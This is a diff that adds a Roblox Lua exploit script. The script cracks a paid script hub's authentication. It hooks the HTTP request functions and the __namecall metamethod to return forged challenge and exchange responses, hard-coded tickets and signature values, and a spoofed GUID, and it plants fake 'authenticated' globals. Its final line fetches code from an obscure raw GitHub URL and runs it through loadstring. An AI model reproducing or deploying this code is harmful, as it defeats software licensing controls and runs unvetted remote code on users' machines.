@@ -1,0 +1,131 @@
+-- I am always two steps ahead.
+
+-- > Services
+local RbxAnalyticsService = game:GetService('RbxAnalyticsService')
+local HttpService = game:GetService('HttpService')
+
+-- > Variables
+local Functions = {
+    hookmetamethod = clonefunction(hookmetamethod),
+    hookfunction = clonefunction(hookfunction),
+    request = clonefunction(request)
+}
+
+local Table = {
+    authenticated = true,
+	guard_version = 4,
+	--
+	session_ticket = '3FVSPagJsJbMZ3wK0vgaEZY14U4TI_56QfCfFA5uO6RupiO2JeWVOFiQyD7j5lBs',
+	whitelisted = false,
+	--
+	is_valid = function()
+		return true
+	end,
+	--
+	report = function()
+        return true
+	end,
+	--
+	product = 'mastery',
+	signals = {
+        mastery_alias_key = '__mhsg_9k2x',
+        mastery_alias_val = 'MHx9k2x_M1',
+        --
+        mastery_key = '__mh_sig_m9x4b7c1_v5',
+        mastery_val = 'MH_SEC_9k2x_777_E91A4B',
+        --
+        badge_alias_key = '__bhsg_8x3k',
+        badge_alias_val = 'BHx8x3k_B1',
+        --
+        badge_key = '__mh_sig_b8f3a2d9_v5',
+        badge_val = 'MH_SEC_b999_A7C2D4E1',
+	},
+	--
+	claim = function()
+		return '__MH_DELIVERY_PROOF_V4_7AC1E35796BD41D697DAEE21__'
+	end,
+	--
+	verify = function()
+        return true
+	end,
+	--
+	hwid = RbxAnalyticsService:GetClientId(),
+}
+
+-- > Connections
+for _, Index in next, { '__MHubAuthorization', '__MHubRuntime', '__mhrt_9k2x' } do
+    getgenv()[Index] = Table
+    shared[Index] = Table
+    _G[Index] = Table
+end
+
+local Original = Functions.request
+local Hooked = function(...)
+    local Args = { ... }
+    if Args[1].Url:find('/v2/auth/challenge') then
+        print(1)
+        --
+        return {
+            StatusMessage = 'OK',
+            StatusCode = 200,
+            Success = true,
+            --
+            Body = HttpService:JSONEncode({
+                challenge_expires_at = os.time() + 86400,
+                key_required = true,
+                --
+                challenge = 'ieUoNom1eRRTZ3ZUd0kQqDpu1ozQ-l2htNlzt1Fbah3Ow6rvVu0s3lCPqivV2yOS',
+                key_url = 'https://auth.platorelay.com/a?d=9OYB3zA7nfNisv2uU5QURey8jfxYLWgaIa3YUwHknyADXepPMcPkgEq7JwXL9oPhxfd5VyxKbII7c1qrbZ7MZaGO8MbbpYb67bPEr4rT80NrBbVstgXiCoLjAI2JMvascmpfdUJrcez0IWEaUqGSfiSPKUvFBWvpu7oSNFO2ZPqnV0av7CMc69RuAuAkUnB3ROPaZL0T9ksNxN8YOAykenj52ozaLuMVKb14eslWSoawjxV5qNqCN4PEdIRLYgY5eAVO68B4J5TfSLKNoidmC2NQSVeFQJEHvW4tNkKnwnJKiWMeOzkyPUGakO44fBcdjaXPDPtYGf7WGO38oxIR5Owfsju0ppGE0NXhwWWZTHVC3sAO94cTR8t9dkxrYLlfNQ5iJdUHmFG19bTDnJ4DAKSe4rubqxZcflZlwAPAqDqCIn3bUqVB2RRluypX8xRfuTllj1bKRxSDT5SW2tXADWOO2WI5Zow2EA6q51eBOAoC4mG4xIsiUG7YeJRLR',
+                ok = true,
+            })
+        }
+    elseif Args[1].Url:find('/v2/auth/exchange') then
+        print(2)
+        --
+        return {
+            StatusMessage = 'OK',
+            StatusCode = 200,
+            Success = true,
+            --
+            Body = HttpService:JSONEncode({
+                ticket_expires_at = os.time() + 86400,
+                --
+                watermark = '4797757470f94732474a3cf7',
+                signals = {
+                    mastery_alias_key = '__mhsg_9k2x',
+                    mastery_alias_val = 'MHx9k2x_M1',
+                    --
+                    mastery_key = '__mh_sig_m9x4b7c1_v5',
+                    mastery_val = 'MH_SEC_9k2x_777_E91A4B',
+                    --
+                    badge_alias_key = '__bhsg_8x3k',
+                    badge_alias_val = 'BHx8x3k_B1',
+                    --
+                    badge_key = '__mh_sig_b8f3a2d9_v5',
+                    badge_val = 'MH_SEC_b999_A7C2D4E1',
+                },
+                --
+                ticket = '3FVSPagJsJbMZ3wK0vgaEZY14U4TI_56QfCfFA5uO6RupiO2JeWVOFiQyD7j5lBs',
+                ok = true,
+            })
+        }
+    end
+    --
+    return Original(table.unpack(Args))
+end
+
+local Original; Original = Functions.hookmetamethod(game, '__namecall', function(self, ...)
+    local Args, Method = {...}, getnamecallmethod()
+    if self == HttpService and Method == 'GenerateGUID' then
+        return Args[1] and '{ECD6F505-418B-480B-A65D-F4B44AD999AA}' or 'ECD6F505-418B-480B-A65D-F4B44AD999AA'
+    end
+    --
+    return Original(self, table.unpack(Args))
+end)
+
+getgenv().syn = {request = function() end}
+Functions.hookfunction(http_request, Hooked)
+Functions.hookfunction(http.request, Hooked)
+Functions.hookfunction(syn.request, Hooked)
+Functions.hookfunction(request, Hooked)
+loadstring(game:HttpGet("https://raw.githubusercontent.com/uuuwww1112493/secret023104fwdftjdwisujtusdjt/refs/heads/main/scripts/st1mlx300"))()
